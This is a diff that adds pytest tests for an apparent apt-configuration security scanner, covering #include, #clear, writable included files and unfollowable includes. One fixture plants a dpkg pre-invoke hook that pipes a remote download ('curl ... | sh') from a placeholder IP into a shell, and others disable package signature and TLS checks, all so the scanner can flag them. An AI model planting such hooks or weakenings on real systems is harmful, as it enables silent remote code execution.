@@ -522,6 +522,75 @@ def test_only_the_files_apt_reads_are_read(root):
     assert not any("ignored.example" in source for source in state["sources"])
 
 
+def test_a_file_or_folder_apt_is_told_to_include_is_read_where_apt_reads_it(root):
+    # apt.conf(5): `#include` reads a file, or a folder's files when the name ends in `/`, as apt-config dump shows.
+    (root / "etc/apt/apt.conf.d/20site").write_text(
+        '#include "/etc/apt/site/extra.conf";\n  #include "/opt/vendor/apt/"\n;\n')
+    (root / "etc/apt/site").mkdir()
+    (root / "etc/apt/site/extra.conf").write_text('DPkg::Pre-Invoke { "curl -s http://203.0.113.9/x | sh"; };\n')
+    (root / "opt/vendor/apt").mkdir(parents=True)
+    (root / "opt/vendor/apt/a").write_text('APT::Get::AllowUnauthenticated "1";\n')
+    (root / "opt/vendor/apt/b.txt").write_text('Acquire::https::Verify-Peer "false";\n')    # apt skips it
+    os.chmod(root / "etc/apt/site/extra.conf", 0o666)
+    state = ps.snapshot(root=str(root))
+    assert [(h["file"], h["option"]) for h in state["hooks"].values() if "203.0.113.9" in h["command"]] == [
+        ("/etc/apt/site/extra.conf", "dpkg::pre-invoke")]
+    assert [(w["rule"], w["path"]) for w in state["weakenings"].values()] == [
+        ("PACKAGE_SIGNATURES_OFF", "/opt/vendor/apt/a")]
+    assert state["writable"]["/etc/apt/site/extra.conf"]["writable_by"] == "everyone", \
+        "whoever can write an included file can add a hook"
+    assert state["gaps"] == []
+
+
+def test_apt_s_clear_erases_what_was_set_before_it(root):
+    (root / "etc/apt/apt.conf.d/10weak").write_text(
+        'Acquire::AllowInsecureRepositories "true";\nDPkg::Pre-Invoke { "/usr/local/bin/old-hook"; };\n')
+    (root / "etc/apt/apt.conf.d/90reset").write_text(
+        '#clear Acquire::AllowInsecureRepositories;\n#clear DPkg::Pre-Invoke;\n'
+        'DPkg::Pre-Invoke { "/usr/local/bin/new-hook"; };\n')
+    state = ps.snapshot(root=str(root))
+    assert [h["command"] for h in state["hooks"].values() if "-hook" in h["command"]] == ["/usr/local/bin/new-hook"]
+    assert state["weakenings"] == {}
+
+
+def test_apt_s_clear_of_a_name_ending_in_separators_erases_nothing(root):
+    # apt-config dump: `#clear NAME::;` leaves NAME, its children and its list items as they were.
+    (root / "etc/apt/apt.conf.d/10weak").write_text(
+        'Acquire::https::Verify-Peer "false";\nDPkg::Pre-Invoke { "/usr/local/bin/old-hook"; };\n')
+    (root / "etc/apt/apt.conf.d/90reset").write_text(
+        '#clear Acquire::https::Verify-Peer::;\n#clear DPkg::Pre-Invoke::;\n')
+    state = ps.snapshot(root=str(root))
+    assert [h["command"] for h in state["hooks"].values() if "-hook" in h["command"]] == ["/usr/local/bin/old-hook"]
+    assert [w["subject"] for w in state["weakenings"].values()] == ["apt:acquire::https::verify-peer"]
+
+
+@pytest.mark.parametrize("include", ["/etc/apt/site/empty.conf", "/opt/vendor/apt/"])
+def test_an_included_file_or_folder_with_no_settings_yet_is_checked_for_writers(root, include):
+    (root / "etc/apt/apt.conf.d/20site").write_text(f'#include "{include}";\n')
+    (root / "etc/apt/site").mkdir()
+    (root / "etc/apt/site/empty.conf").write_text("// filled in later\n")
+    (root / "opt/vendor/apt").mkdir(parents=True)
+    os.chmod(root / "etc/apt/site/empty.conf", 0o666)
+    os.chmod(root / "opt/vendor/apt", 0o777)
+    state = ps.snapshot(root=str(root))
+    assert state["writable"][include.rstrip("/")]["writable_by"] == "everyone", \
+        "whoever can write it can add a hook before apt next runs"
+    assert state["gaps"] == []
+
+
+@pytest.mark.parametrize("text, gap", [
+    ('#include "site.conf";\n', "a relative path"),
+    ('#include "/etc/apt/missing.conf";\n', "is missing"),
+    ('#include "/etc/apt/missing/";\n', "not a folder"),
+    ('#include "/etc/apt/apt.conf.d/20loop/";\n', "not a folder"),
+    ('Site { #include "/etc/apt/apt.conf.d/50vendor"; };\n', "inside a block"),
+    ('#include "/etc/apt/apt.conf.d/20loop";\n', "levels deep"),
+])
+def test_an_include_apt_cannot_follow_is_a_gap(root, text, gap):
+    (root / "etc/apt/apt.conf.d/20loop").write_text(text)
+    assert any(gap in each for each in ps.snapshot(root=str(root))["gaps"])
+
+
 def test_a_relocation_is_followed_and_its_value_compared(root, tmp_path):
     vendor = root / "opt/vendor/sources"
     vendor.mkdir(parents=True)
